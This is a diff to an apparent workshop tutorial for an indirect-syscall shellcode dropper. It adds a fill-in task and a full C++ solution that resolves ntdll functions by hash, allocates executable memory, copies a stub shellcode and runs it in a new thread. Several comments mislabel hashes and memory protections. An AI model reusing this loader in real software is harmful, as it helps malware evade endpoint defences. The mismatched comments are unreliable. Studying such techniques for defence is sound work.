@@ -189,6 +189,111 @@ static LPVOID GetFunctionAddr(HMODULE module, DWORD myHash) {
      
 </details>
 
+### Main Function 
+#### Task 
+In the main function, the code is almost complete, but you need to complete or insert the hashes calculated earlier for the native function in the right place. This is very important for the next step or task, so that our indirect syscall dropper is finally able to retrieve the correct SSN for each function.
+<details>
+<summary>Code</summary>
+    
+```C++
+
+addr = GetFunctionAddr(ntdll, 18887768681269);
+
+```
+     
+</details>
+
+
+If it was not possible for you to complete this code section, don`t worry it will work next time and additionally you can find the complete code in the following solution section.
+<details>
+<summary>Solution</summary>
+    
+```C++
+
+int main() {
+    // Define shellcode to be injected.
+    const char shellcode[] = "\xfc\x48\x83";
+
+
+    PVOID BaseAddress = NULL; // Base address for the shellcode
+    SIZE_T RegionSize = sizeof(shellcode); // Size of the shellcode region
+
+    LPVOID addr = NULL; // Address of the function in ntdll.dll
+    DWORD syscallNum = NULL; // Syscall number
+    INT_PTR syscallAddr = NULL; // Address of the syscall instruction
+
+    // Retrieve handle to ntdll.dll
+    HMODULE ntdll = GetModule(4097367);
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+
+    addr = GetFunctionAddr(ntdll, 18887768681269);     // Retrieve the address of the function within ntdll.dll that corresponds to the hash 8454456120 (NtAllocateVirtualMemory)
+    syscallNum = GetsyscallNum(addr);		       // Based on the address of the function, use the GetSyscallNum function to get the S  
+    syscallAddr = GetsyscallInstr(addr);	      // Now that we have the address of the function, we can find out what the address of the syscall instruction is.
+
+    PrepareSSN(syscallNum);			// Call the external defined function PrepareSSN defined in syscalls.h to store the SSN and then pass it to the MASM code. 
+    PrepareSyscallInst(syscallAddr);               // Call the external defined function PrepareSyscallInst defined in syscalls.h to store the address of the syscall instruction and then pass it to the MASM code.
+
+    // Allocate memory for the shellcode
+    NtAllocateVirtualMemory(NtCurrentProcess(), &BaseAddress, 0, &RegionSize, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+
+    // Copy the shellcode into the allocated memory region
+    memcpy(BaseAddress, shellcode, sizeof(shellcode));
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+
+    HANDLE hThread; // Handle to the newly created thread
+    DWORD OldProtect = NULL; // Previous protection level of the memory region
+
+    // Retrieve the address of NtProtectVirtualMemory in ntdll.dll
+    addr = GetFunctionAddr(ntdll, 6180333595348);
+    syscallNum = GetsyscallNum(addr);
+    syscallAddr = GetsyscallInstr(addr);
+    PrepareSSN(syscallNum);
+    PrepareSyscallInst(syscallAddr);
+
+    // Change the protection level of the memory region to PAGE_EXECUTE_READWRITE
+    NtProtectVirtualMemory(NtCurrentProcess(), &BaseAddress, &RegionSize, PAGE_EXECUTE_READ, &OldProtect);
+
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+    HANDLE hHostThread = INVALID_HANDLE_VALUE; // Handle to the host thread
+
+    // Retrieve the address of NtCreateThreadEx in ntdll.dll
+    addr = GetFunctionAddr(ntdll, 8454456120);
+    syscallNum = GetsyscallNum(addr);
+    syscallAddr = GetsyscallInstr(addr);
+    PrepareSSN(syscallNum);
+    PrepareSyscallInst(syscallAddr);
+    NtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL, NtCurrentProcess(), (LPTHREAD_START_ROUTINE)BaseAddress, NULL, FALSE, NULL, NULL, NULL, NULL);
+
+
+    //--------------------------------------------------------------------------------------------------------------------------------
+
+    // Retrieve the address of NtWaitForSingleObject in ntdll.dll
+    addr = GetFunctionAddr(ntdll, 2060238558140);
+    syscallNum = GetsyscallNum(addr);
+    syscallAddr = GetsyscallInstr(addr);
+    PrepareSSN(syscallNum);
+    PrepareSyscallInst(syscallAddr);
+    NtWaitForSingleObject(hThread, FALSE, NULL);
+
+    return 0;
+}
+
+```
+     
+</details>
+
+
+### SSN Retrieval  
+
 
 
 ## Limitations
